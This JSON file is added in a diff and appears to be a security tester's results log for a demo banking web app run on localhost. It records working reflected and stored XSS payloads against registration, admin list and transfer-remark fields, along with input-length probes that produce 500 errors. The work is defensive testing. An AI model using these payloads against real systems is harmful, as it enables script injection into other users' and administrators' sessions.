@@ -1,0 +1,233 @@
+{
+  "date": "2026-12-21",
+  "tester": "黄思愽",
+  "system": "mybank V1.0 GitHub main ca6d5eb isolated build",
+  "reflected_xss": [
+    {
+      "id": "BUG-HUANG-REG-001",
+      "kind": "reflected_xss",
+      "url": "http://127.0.0.1:8080/bank/register",
+      "browser": "159.0.4402.55",
+      "normal_title": "注册个人网银 - 东部银行",
+      "payload": "\"><script>alert(\"BUG-HUANG-REG-001\");window.addEventListener('load',function(){document.title='BUG-HUANG-REG-001';document.body.setAttribute('style','background:#ffffff');document.body.innerHTML='<div style=\"padding:48px;font-family:Arial,sans-serif;color:#b00020\"><h1>BUG-HUANG-REG-001</h1><p>Reflected script executed via the register realName field after a password-mismatch error.</p></div>';});</script><input value=\"",
+      "injected_field": "realName",
+      "alert_text": "BUG-HUANG-REG-001",
+      "after_title": "BUG-HUANG-REG-001",
+      "body_text": "BUG-HUANG-REG-001\nReflected script executed via the register realName field after a password-mismatch error.",
+      "screenshot": "BUG-HUANG-REG-001_注册失败页realName回显XSS执行后.png",
+      "screenshot_saved": true,
+      "screenshot_size": [
+        1336,
+        758
+      ],
+      "screenshot_sha256": "142fb85d370681e3c2dc7934193c4ba695e36efffac70603e2d07750b8cb4be6",
+      "result": "PASS: script executed; alert observed; DOM marker rendered"
+    },
+    {
+      "id": "BUG-HUANG-ADMIN-CUST-001",
+      "kind": "reflected_xss_admin",
+      "path": "/admin/customer/list",
+      "browser": "159.0.4402.55",
+      "login_ok": true,
+      "normal_title": "客户管理 - 东部银行柜台管理",
+      "payload": "\"><script>alert(\"BUG-HUANG-ADMIN-CUST-001\");window.addEventListener('load',function(){document.title='BUG-HUANG-ADMIN-CUST-001';document.body.setAttribute('style','background:#ffffff');document.body.innerHTML='<div style=\"padding:48px;font-family:Arial,sans-serif;color:#b00020\"><h1>BUG-HUANG-ADMIN-CUST-001</h1><p>Reflected script executed via the keyword parameter on the admin customer list.</p></div>';});</script><input value=\"",
+      "payload_url": "http://127.0.0.1:8080/bank/admin/customer/list?keyword=%22%3E%3Cscript%3Ealert%28%22BUG-HUANG-ADMIN-CUST-001%22%29%3Bwindow.addEventListener%28%27load%27%2Cfunction%28%29%7Bdocument.title%3D%27BUG-HUANG-ADMIN-CUST-001%27%3Bdocument.body.setAttribute%28%27style%27%2C%27background%3A%23ffffff%27%29%3Bdocument.body.innerHTML%3D%27%3Cdiv+style%3D%22padding%3A48px%3Bfont-family%3AArial%2Csans-serif%3Bcolor%3A%23b00020%22%3E%3Ch1%3EBUG-HUANG-ADMIN-CUST-001%3C%2Fh1%3E%3Cp%3EReflected+script+executed+via+the+keyword+parameter+on+the+admin+customer+list.%3C%2Fp%3E%3C%2Fdiv%3E%27%3B%7D%29%3B%3C%2Fscript%3E%3Cinput+value%3D%22",
+      "alert_text": "BUG-HUANG-ADMIN-CUST-001",
+      "after_title": "BUG-HUANG-ADMIN-CUST-001",
+      "body_text": "BUG-HUANG-ADMIN-CUST-001\nReflected script executed via the keyword parameter on the admin customer list.",
+      "screenshot": "BUG-HUANG-ADMIN-CUST-001_客户管理关键字XSS执行后.png",
+      "screenshot_saved": true,
+      "screenshot_size": [
+        1336,
+        758
+      ],
+      "screenshot_sha256": "9b99983c22d2c85455c251bd47c4e644281b6ed28bb36ac15bcb8ed7d4aa1c7f",
+      "result": "PASS: script executed; alert observed; DOM marker rendered"
+    },
+    {
+      "id": "BUG-HUANG-ADMIN-ACCT-001",
+      "kind": "reflected_xss_admin",
+      "path": "/admin/account/list",
+      "browser": "159.0.4402.55",
+      "login_ok": true,
+      "normal_title": "账户管理 - 东部银行柜台管理",
+      "payload": "\"><script>alert(\"BUG-HUANG-ADMIN-ACCT-001\");window.addEventListener('load',function(){document.title='BUG-HUANG-ADMIN-ACCT-001';document.body.setAttribute('style','background:#ffffff');document.body.innerHTML='<div style=\"padding:48px;font-family:Arial,sans-serif;color:#b00020\"><h1>BUG-HUANG-ADMIN-ACCT-001</h1><p>Reflected script executed via the keyword parameter on the admin account list.</p></div>';});</script><input value=\"",
+      "payload_url": "http://127.0.0.1:8080/bank/admin/account/list?keyword=%22%3E%3Cscript%3Ealert%28%22BUG-HUANG-ADMIN-ACCT-001%22%29%3Bwindow.addEventListener%28%27load%27%2Cfunction%28%29%7Bdocument.title%3D%27BUG-HUANG-ADMIN-ACCT-001%27%3Bdocument.body.setAttribute%28%27style%27%2C%27background%3A%23ffffff%27%29%3Bdocument.body.innerHTML%3D%27%3Cdiv+style%3D%22padding%3A48px%3Bfont-family%3AArial%2Csans-serif%3Bcolor%3A%23b00020%22%3E%3Ch1%3EBUG-HUANG-ADMIN-ACCT-001%3C%2Fh1%3E%3Cp%3EReflected+script+executed+via+the+keyword+parameter+on+the+admin+account+list.%3C%2Fp%3E%3C%2Fdiv%3E%27%3B%7D%29%3B%3C%2Fscript%3E%3Cinput+value%3D%22",
+      "alert_text": "BUG-HUANG-ADMIN-ACCT-001",
+      "after_title": "BUG-HUANG-ADMIN-ACCT-001",
+      "body_text": "BUG-HUANG-ADMIN-ACCT-001\nReflected script executed via the keyword parameter on the admin account list.",
+      "screenshot": "BUG-HUANG-ADMIN-ACCT-001_账户管理关键字XSS执行后.png",
+      "screenshot_saved": true,
+      "screenshot_size": [
+        1336,
+        758
+      ],
+      "screenshot_sha256": "be3fb1ae352ba7594d17e4e48b905daad4dc826f394d7d3f35c848a94571989c",
+      "result": "PASS: script executed; alert observed; DOM marker rendered"
+    },
+    {
+      "id": "BUG-HUANG-ADMIN-LOAN-001",
+      "kind": "reflected_xss_admin",
+      "path": "/admin/loan/list",
+      "browser": "159.0.4402.55",
+      "login_ok": true,
+      "normal_title": "贷款审批 - 东部银行柜台管理",
+      "payload": "\"><script>alert(\"BUG-HUANG-ADMIN-LOAN-001\");window.addEventListener('load',function(){document.title='BUG-HUANG-ADMIN-LOAN-001';document.body.setAttribute('style','background:#ffffff');document.body.innerHTML='<div style=\"padding:48px;font-family:Arial,sans-serif;color:#b00020\"><h1>BUG-HUANG-ADMIN-LOAN-001</h1><p>Reflected script executed via the keyword parameter on the admin loan list.</p></div>';});</script><input value=\"",
+      "payload_url": "http://127.0.0.1:8080/bank/admin/loan/list?keyword=%22%3E%3Cscript%3Ealert%28%22BUG-HUANG-ADMIN-LOAN-001%22%29%3Bwindow.addEventListener%28%27load%27%2Cfunction%28%29%7Bdocument.title%3D%27BUG-HUANG-ADMIN-LOAN-001%27%3Bdocument.body.setAttribute%28%27style%27%2C%27background%3A%23ffffff%27%29%3Bdocument.body.innerHTML%3D%27%3Cdiv+style%3D%22padding%3A48px%3Bfont-family%3AArial%2Csans-serif%3Bcolor%3A%23b00020%22%3E%3Ch1%3EBUG-HUANG-ADMIN-LOAN-001%3C%2Fh1%3E%3Cp%3EReflected+script+executed+via+the+keyword+parameter+on+the+admin+loan+list.%3C%2Fp%3E%3C%2Fdiv%3E%27%3B%7D%29%3B%3C%2Fscript%3E%3Cinput+value%3D%22",
+      "alert_text": "BUG-HUANG-ADMIN-LOAN-001",
+      "after_title": "BUG-HUANG-ADMIN-LOAN-001",
+      "body_text": "BUG-HUANG-ADMIN-LOAN-001\nReflected script executed via the keyword parameter on the admin loan list.",
+      "screenshot": "BUG-HUANG-ADMIN-LOAN-001_贷款审批关键字XSS执行后.png",
+      "screenshot_saved": true,
+      "screenshot_size": [
+        1336,
+        758
+      ],
+      "screenshot_sha256": "bf85c7a91a874a855eb18d848ed46a42f680b91e1877ea1464d551f22326007f",
+      "result": "PASS: script executed; alert observed; DOM marker rendered"
+    }
+  ],
+  "stored_xss": [
+    {
+      "id": "BUG-HUANG-STORED-NAME-001",
+      "kind": "stored_xss_realName_to_admin_customer_list",
+      "payload": "<svg/onload=document.body.style.background='red'>",
+      "payload_length": 49,
+      "register_status": 302,
+      "register_location": "/bank/login",
+      "register_body_if_error": null,
+      "raw_admin_list_file": "BUG-HUANG-STORED-NAME-001_管理端客户列表_原始响应.html",
+      "raw_contains_payload": true,
+      "raw_excerpt": "ono\">xssdemo01</td>\n                <td><svg/onload=document.body.style.background='red'></td>\n                <td clas",
+      "body_style": "background: red;",
+      "computed_bg": "rgb(255, 0, 0)",
+      "after_title": "客户管理 - 东部银行柜台管理",
+      "contains_new_customer": true,
+      "excerpt": "东部银行\n柜台业务管理系统\n数据看板\n客户与账户\n客户管理\n账户管理\n交易与信贷\n交易流水\n贷款审批\n其它\n前台网银\n退出登录\n客户管理\n系统管理员（管理员）\n退出\n客户列表（共 5 户）\n            全部状态\n            正常\n            已冻结\n         查询\n重置\nID 登录名 姓名 身份证号 手机号 账户数 总余额（元） 状态 注册时间 操作\n5 xssdemo01 110101********0099 13900000099 0 0.00 正常 2026-12-21 08:15\n冻结\n4 yang 杨繁荣 362528********0624 13576051848 0 0.00 正常 2026-12-15 08:22\n冻结\n3 wang",
+      "screenshot": "BUG-HUANG-STORED-NAME-001_后台客户列表存储型XSS执行后.png",
+      "screenshot_saved": true,
+      "screenshot_size": [
+        1336,
+        758
+      ],
+      "screenshot_sha256": "7a60cde2e5e6aa9ddfd6f7dbe852e08db48178bd63e72abf317a6632398ea7b0",
+      "result": "PASS: stored realName markup executed when admin opened customer list (body background computed red)"
+    },
+    {
+      "id": "BUG-HUANG-STORED-MEMO-001",
+      "kind": "stored_xss_transfer_remark_to_admin_txn_list",
+      "payload": "<img src=x onerror=\"alert('MEMO-XSS');document.body.style.background='red'\">",
+      "payload_length": 76,
+      "login_status": 302,
+      "transfer_http": 200,
+      "transfer_body": "{\"code\":200,\"message\":\"转账成功\",\"data\":null,\"timestamp\":1797812140286,\"success\":true}",
+      "raw_admin_list_file": "BUG-HUANG-STORED-MEMO-001_管理端流水列表_原始响应.html",
+      "raw_payload_occurrences": 2,
+      "raw_excerpt": "</td>\n                <td class=\"text-muted\"><img src=x onerror=\"alert('MEMO-XSS');document.body.style.background='red'\"></td>\n            </tr>\n      ",
+      "alerts": [
+        "MEMO-XSS",
+        "MEMO-XSS"
+      ],
+      "computed_bg": "rgb(255, 0, 0)",
+      "after_title": "交易流水 - 东部银行柜台管理",
+      "body_excerpt": "东部银行\n柜台业务管理系统\n数据看板\n客户与账户\n客户管理\n账户管理\n交易与信贷\n交易流水\n贷款审批\n其它\n前台网银\n退出登录\n交易流水\n系统管理员（管理员）\n退出\n全行交易流水（共 13 笔）\n            全部类型\n            开户存入\n            现金存款\n            现金取款\n            转账转出\n            转账转入\n            贷款放款\n            贷款还款\n         查询\n重置\n交易时间 流水号 账号 客户 类型 金额（元） 交易后余额 渠道 备注\n2026-12-21 08:15:40 TN20261221081540281988 6222020000000002 张伟 转账",
+      "screenshot": "BUG-HUANG-STORED-MEMO-001_转账附言存储型XSS在管理端流水执行后.png",
+      "screenshot_saved": true,
+      "screenshot_size": [
+        1336,
+        758
+      ],
+      "screenshot_sha256": "5af9c36e284adc8c4fc4870ce0b91b185988b8a8cdbf610e0b8c0ec0dffdea52",
+      "result": "PASS: stored transfer remark executed alerts in admin txn list"
+    }
+  ],
+  "profile_length_probe": {
+    "reg": {
+      "status": 200,
+      "location": null,
+      "bytes": 3005,
+      "raw_alert_occurrences": 5,
+      "raw_fields": {
+        "username": true,
+        "realName": true,
+        "idCard": true,
+        "phone": true,
+        "email": true
+      },
+      "file": "BUG-HUANG-REG-001_注册失败页_xss_response.html",
+      "sha256": "fd89267e31ef3455f68dba5155d7f17b0f4ef36207ec8b82503a55089aacd275"
+    },
+    "profile": {
+      "realName51": {
+        "status": 200,
+        "location": null,
+        "title": "操作提示 - 东部银行",
+        "contains_system_busy": true,
+        "contains_error_code_500": true,
+        "contains_saved": false,
+        "contains_length_hint": false,
+        "bytes": 879,
+        "file": "BUG-HUANG-PROFILE-001_超长realName_系统错误页.html",
+        "sha256": "f1c5f9f2346ec8b6ad50b0091699fd97c653fbdbbab8766ceaabfa22d1724b60"
+      },
+      "email101": {
+        "status": 200,
+        "location": null,
+        "title": "操作提示 - 东部银行",
+        "contains_system_busy": true,
+        "contains_error_code_500": true,
+        "contains_saved": false,
+        "contains_length_hint": false,
+        "bytes": 879
+      },
+      "address201": {
+        "status": 200,
+        "location": null,
+        "title": "操作提示 - 东部银行",
+        "contains_system_busy": true,
+        "contains_error_code_500": true,
+        "contains_saved": false,
+        "contains_length_hint": false,
+        "bytes": 879
+      }
+    },
+    "wildcard": {
+      "客户管理": {
+        "path": "/admin/customer/list",
+        "percent_count": 4,
+        "no_match_count": 0,
+        "status": 200
+      },
+      "账户管理": {
+        "path": "/admin/account/list",
+        "percent_count": 5,
+        "no_match_count": 0,
+        "status": 200
+      },
+      "贷款审批": {
+        "path": "/admin/loan/list",
+        "percent_count": 2,
+        "no_match_count": 0,
+        "status": 200
+      },
+      "交易流水": {
+        "path": "/admin/txn/list",
+        "percent_count": 11,
+        "no_match_count": 0,
+        "status": 200
+      }
+    },
+    "profile_screenshot": {
+      "title": "操作提示 - 东部银行",
+      "body": "⚠️\n系统繁忙，请稍后重试\n错误码：500\n请求地址：/bank/customer/profile\n返回我的首页\n返回上一页",
+      "file": "BUG-HUANG-PROFILE-001_超长姓名资料更新系统错误页.png",
+      "saved": true,
+      "size": [
+        1336,
+        758
+      ],
+      "sha256": "e3349ba642dd642e77e09caeb4ba64520c0898488808203dd354b81b01371a25"
+    },
+    "profile_after": {}
+  }
+}
